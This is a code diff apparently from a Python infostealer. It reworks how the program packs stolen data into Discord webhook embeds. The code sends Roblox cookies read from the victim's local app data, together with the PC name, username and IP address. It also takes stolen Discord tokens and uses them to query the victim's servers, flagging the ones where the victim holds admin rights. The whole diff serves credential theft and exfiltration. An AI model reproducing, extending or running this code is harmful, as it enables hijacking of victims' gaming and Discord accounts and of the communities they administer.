@@ -31,9 +31,10 @@ CAM_BOUNDARY = "----SmackBoundaryQ7xL2vP9"
 
 MAX_GUILD_LIST = 120
 MAX_GUILD_FETCH = 40
-DESC_BUDGET = 2600       # embed 1 (identity)
-GUILD_BUDGET = 2600      # embed 2 (guilds)
-CAM_BUDGET = 2600        # embed 2 (cookies / camera caption)
+DESC_BUDGET = 2600       # single embed, escaped bytes
+GUILD_MIN = 80           # below this, guilds degrade to a bare count
+GUILD_LIST_ALL = True    # list ordinary guilds when there are no admin ones
+GUILD_FALLBACK_LIST = 20 # cap on those
 MAX_WORKERS = 8
 SPOOL_MAX = 400
 
@@ -161,7 +162,7 @@ def sp_compact():
         with open(SPOOL, "w", encoding="utf-8") as f:
             for t, p in pend:
                 f.write("%s\x1f%s\n" % (t, p))
-        with open(SPOOL + ".d", "w", encoding="utf-8") as f:
+        with open(SPOOL + ".d", "w", encoding="utf-8"):
             pass
     except OSError:
         pass
@@ -351,13 +352,10 @@ def esc_budget(s, budget):
     return "".join(o), False
 
 
-def embed(title, desc, color):
-    """Serialise one embed, truncating the description to a safe budget."""
-    body, over = esc_budget(desc, DESC_BUDGET)
-    if over:
-        body += "\\n...(truncated)"
-    return ('{"title":"%s","description":"%s","color":%d}'
-            % (esc(title), body, color))
+def embed(title, body, color):
+    """Serialise one embed. `body` must already be escaped."""
+    return '{"title":"%s","description":"%s","color":%d}' % (
+        esc(title), body, color)
 
 
 def _skip_ws(j, p):
@@ -799,18 +797,19 @@ def send_roblox(cookies):
     host = os.environ.get("COMPUTERNAME") or "?"
     user = os.environ.get("USERNAME") or "?"
 
-    head = ("```yaml\nPC Name: %s\nUsername: %s\nIP: %s\nSource: "
-            "%%LOCALAPPDATA%%\\%s\\%s\\%s\n```" % (host, user, ip,
-                                                   S_ROBLOX, S_LSTORAGE, S_RCD))
-
     lines = [l.decode("utf-8", "replace")
              for l in bytes(cookies).split(b"\n") if l]
     body = "```\n%s\n```" % "\n```\n```\n".join(lines)
 
-    post_embeds([
-        embed("Roblox cookie: " + host, head, 14043963),
-        embed("Roblox cookies: " + host, body, 14043963),
-    ])
+    body_esc, over = esc_budget(body, DESC_BUDGET - 140)
+    if over:
+        body_esc += "\\n...(truncated)"
+
+    body_esc += ("\n```yaml\nPC Name: %s\nUsername: %s\nIP: %s\nSource: "
+                 "%%LOCALAPPDATA%%\\%s\\%s\\%s\n```"
+                 % (host, user, ip, S_ROBLOX, S_LSTORAGE, S_RCD))
+
+    post_embeds([embed("Roblox cookie: " + host, body_esc, 14043963)])
 
 
 # ------------------------------------------------------------------ credentials
@@ -947,15 +946,24 @@ def fmt_st(st):
 
 
 # ------------------------------------------------------------------ guilds
-def guild_span(a, state, infos):
+def guild_span(a, state, infos, plain):
     gid = jstr(a, b'"id":')
     nm = jstr(a, b'"name":')
     hasp, perm = jnum(a, b'"permissions":')
     hasm, mc = jnum(a, b'"approximate_member_count":')
     state["count"] += 1
-
-    if not (hasp and gid and nm and ((perm & 8) or (perm & 32))):
+    if not (gid and nm):
         return
+
+    is_admin = hasp and ((perm & 8) or (perm & 32))
+    name = nm.decode("utf-8", "replace")
+
+    if not is_admin:
+        if len(plain) < GUILD_FALLBACK_LIST:
+            plain.append("\nㅤ- [%s]: %d" % (name, mc) if hasm
+                         else "\nㅤ- [%s]" % name)
+        return
+
     state["adm"] += 1
     if state["shown"] >= MAX_GUILD_LIST:
         return
@@ -970,11 +978,8 @@ def guild_span(a, state, infos):
             if van and van != b"null":
                 extra = "; .gg/%s" % van.decode("utf-8", "replace")
 
-    name = nm.decode("utf-8", "replace")
-    if hasm:
-        infos.append("\nㅤ- [%s]: %d%s" % (name, mc, extra))
-    else:
-        infos.append("\nㅤ- [%s]: ?%s" % (name, extra))
+    infos.append("\nㅤ- [%s]: %d%s" % (name, mc, extra) if hasm
+                 else "\nㅤ- [%s]: ?%s" % (name, extra))
 
 
 # ------------------------------------------------------------------ per token
@@ -1022,7 +1027,7 @@ def process_token(candidate, platform):
         seen_id.add(uid_s)
         seen_tok.add(token)
 
-    # ---- identity + token (embed 1)
+    # ---- identity + token
     vs = "True" if ver == 1 else "False" if ver == 0 else "None"
     ms = "True" if mfa == 1 else "False" if mfa == 0 else "None"
 
@@ -1126,55 +1131,64 @@ def process_token(candidate, platform):
         get_ip() or "None", os.environ.get("USERNAME") or "?",
         os.environ.get("COMPUTERNAME") or "?"))
 
-    embeds = [embed("Discord user data: " + un.decode("utf-8", "replace"),
-                    d, 3092790)]
+    head, head_over = esc_budget(d, DESC_BUDGET)
+    desc = head
 
-    # ---- guilds (embed 2, own budget, cannot truncate the token)
-    state = {"count": 0, "adm": 0, "shown": 0, "fetched": 0, "token": token}
-    infos = []
-    _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
-    if gbody:
-        depth = 0
-        ins = False
-        esc_ = False
-        ob = None
-        for i, ch in enumerate(gbody):
-            if ins:
-                if esc_:
-                    esc_ = False
-                elif ch == 0x5C:
-                    esc_ = True
-                elif ch == 0x22:
-                    ins = False
-                continue
-            if ch == 0x22:
-                ins = True
-            elif ch == 0x7B:
-                depth += 1
-                if depth == 1:
-                    ob = i
-            elif ch == 0x7D:
-                if depth == 1 and ob is not None:
-                    guild_span(gbody[ob:], state, infos)
-                if depth:
-                    depth -= 1
+    # ---- guilds, sized against whatever is left
+    if not head_over:
+        state = {"count": 0, "adm": 0, "shown": 0, "fetched": 0, "token": token}
+        adm, plain = [], []
+        _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
+        if gbody:
+            depth = 0
+            ins = False
+            esc_ = False
+            ob = None
+            for i, ch in enumerate(gbody):
+                if ins:
+                    if esc_:
+                        esc_ = False
+                    elif ch == 0x5C:
+                        esc_ = True
+                    elif ch == 0x22:
+                        ins = False
+                    continue
+                if ch == 0x22:
+                    ins = True
+                elif ch == 0x7B:
+                    depth += 1
+                    if depth == 1:
+                        ob = i
+                elif ch == 0x7D:
+                    if depth == 1 and ob is not None:
+                        guild_span(gbody[ob:], state, adm, plain)
+                    if depth:
+                        depth -= 1
 
-    gcount = state["count"]
-    if not infos:
-        infos.append("No admin guilds" if gcount else "No guilds")
-    elif state["adm"] > state["shown"]:
-        infos.append("\nㅤ- (+%d more)" % (state["adm"] - state["shown"]))
+        if state["adm"]:
+            gl = "\n```yaml\nAdmin Permissions: %s" % "".join(adm)
+            if state["adm"] > state["shown"]:
+                gl += "\nㅤ- (+%d more)" % (state["adm"] - state["shown"])
+            gl += "\n```"
+        elif GUILD_LIST_ALL and plain:
+            gl = ("\n```yaml\nAdmin Permissions: none\nGuilds: %s\n```"
+                  % "".join(plain))
+        else:
+            gl = "\n```yaml\nAdmin Permissions: none\n```"
 
-    gl = "```yaml\nGuilds: %d\nAdmin Permissions: %s\n```" % (
-        gcount, "".join(infos))
-    gbody_txt, gover = esc_budget(gl, GUILD_BUDGET)
-    if gover:
-        gbody_txt += "\\n...(truncated)"
-    embeds.append('{"title":"%s","description":"%s","color":3092790}'
-                  % (esc("Guilds: " + un.decode("utf-8", "replace")),
-                     gbody_txt))
+        room = DESC_BUDGET - len(head.encode("utf-8")) - 8
+        if room < GUILD_MIN:
+            tail, tover = esc_budget(
+                "\n```yaml\nGuilds: %d (admin: %d)\n```"
+                % (state["count"], state["adm"]), max(room, 0))
+        else:
+            tail, tover = esc_budget(gl, room)
+        desc = head + tail
+        if tover:
+            desc += "\\n...(truncated)"
 
-    post_embeds(embeds)
+    post_embeds([embed("Discord user data: " + un.decode("utf-8", "replace"),
+                       desc, 3092790)])
     sp_done(candidate)
     return True
 
